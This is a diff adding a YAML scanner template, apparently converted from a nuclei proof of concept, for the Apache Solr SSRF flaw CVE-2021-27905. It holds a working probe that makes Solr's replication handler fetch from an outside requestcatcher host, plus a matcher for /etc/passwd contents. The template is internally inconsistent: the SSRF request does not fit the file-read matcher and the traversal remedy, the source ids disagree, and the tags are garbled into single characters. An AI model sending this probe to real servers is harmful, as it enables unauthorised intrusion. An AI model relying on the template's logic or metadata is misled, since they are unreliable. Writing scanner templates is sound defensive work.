@@ -1,0 +1,69 @@
+Id:
+VulnIde: 'vuln-Tss-7870'
+Name: 'Apache Solr <= 8.8.1 SSRF & Arbitrary File Read'
+CVEId: 'CVE-2021-27905'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/solr/admin/cores?wt=json'
+    Headers: |-
+      Accept-Language: en
+    Remark: 'nuclei 语料原始请求（已归一化）'
+  - Method: GET
+    Url: '/solr/%7Bcore%7D/replication/?command=fetchindex&masterUrl=https://bugbounty.requestcatcher.com/ssrf'
+    Headers: |-
+      Accept-Language: en
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: |-
+      root:[x*]:0:0:
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Solr <= 8.8.1 SSRF & Arbitrary File Read
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-19633），请求与匹配规则由 nuclei 模板归一化转换：请求序列 2 步，匹配规则 1 条。标签：c,v,e,2,0,2,1,-
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-19633）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=119633
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Solr <= 8.8.1 SSRF & Arbitrary File Read
+    Description: |
+      【语料描述】Apache Solr <= 8.8.1 SSRF & Arbitrary File Read
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-19633），请求与匹配规则由 nuclei 模板归一化转换：请求序列 2 步，匹配规则 1 条。标签：c,v,e,2,0,2,1,-
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-19633）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Apache Solr <= 8.8.1 SSRF & Arbitrary File Read
+    Description: |
+      [Corpus] Apache Solr <= 8.8.1 SSRF & Arbitrary File Read (xsssql aid-19633). Converted from a nuclei-format POC attached to the article; 2 normalized request step(s) and 1 matcher rule(s). Tags: c,v,e,2,0,2,1,-.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
